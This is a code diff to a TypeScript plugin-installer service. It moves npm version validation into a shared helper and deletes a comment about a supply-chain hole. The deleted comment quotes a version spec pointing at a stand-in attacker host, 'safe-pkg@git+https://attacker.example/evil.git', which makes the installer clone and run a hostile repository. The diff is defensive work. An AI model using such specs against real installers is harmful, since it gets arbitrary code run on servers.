@@ -2,6 +2,7 @@ import { HttpException, HttpStatus, Injectable, Logger } from '@nestjs/common';
 import { mkdir, rm } from 'node:fs/promises';
 import { join } from 'node:path';
 import { loadNpmPackageClient } from '../utils/npm-package-client';
+import { isRegistryVersion } from '../utils/registry-version';
 import { AgentPluginAllowlistService } from './allowlist.service';
 
 /**
@@ -29,26 +30,6 @@ import { AgentPluginAllowlistService } from './allowlist.service';
 
 /** Reject absurd versions before they reach the registry. */
 const MAX_VERSION_LENGTH = 256;
-
-/**
- * A registry version specifier, and nothing else.
- *
- * `pacote` resolves `<name>@<spec>` through `npm-package-arg`, which decides
- * the TRANSPORT from the spec's shape — not from the caller's intent. A spec
- * of `git+https://host/x.git` yields `type: 'git'`, and pacote's git fetcher
- * then runs `npm install` on the cloned repository whenever its package.json
- * declares `prepare` / `install` / `preinstall` / `postinstall` / `prepack` /
- * `build`. Verified against the installed npm-package-arg 13.0.2:
- *
- *     npa('safe-pkg@git+https://attacker.example/evil.git').type === 'git'
- *
- * The allowlist only ever sees the package NAME, so a name allowlisted for a
- * legitimate plugin was enough to make the API pod clone and execute an
- * arbitrary repository. Restricting the grammar closes that at the entrance:
- * semver-ish characters and dist-tag words only, with no `:`, `/`, `@` or
- * whitespace, so nothing can name a transport.
- */
-const NPM_VERSION_SPEC = /^[A-Za-z0-9^~><=*][A-Za-z0-9.+~^><=*\- |]*$/;
 
 /** npm's own name grammar: scoped or unscoped, no path or URL characters. */
 const NPM_PACKAGE_NAME = /^(?:@[a-z0-9-*~][a-z0-9-*._~]*\/)?[a-z0-9-~][a-z0-9-._~]*$/;
@@ -138,7 +119,7 @@ export class AgentPluginNpmSource {
             );
         }
 
-        if (!NPM_VERSION_SPEC.test(requested)) {
+        if (!isRegistryVersion(requested)) {
             throw new HttpException(
                 {
                     statusCode: HttpStatus.CONFLICT,
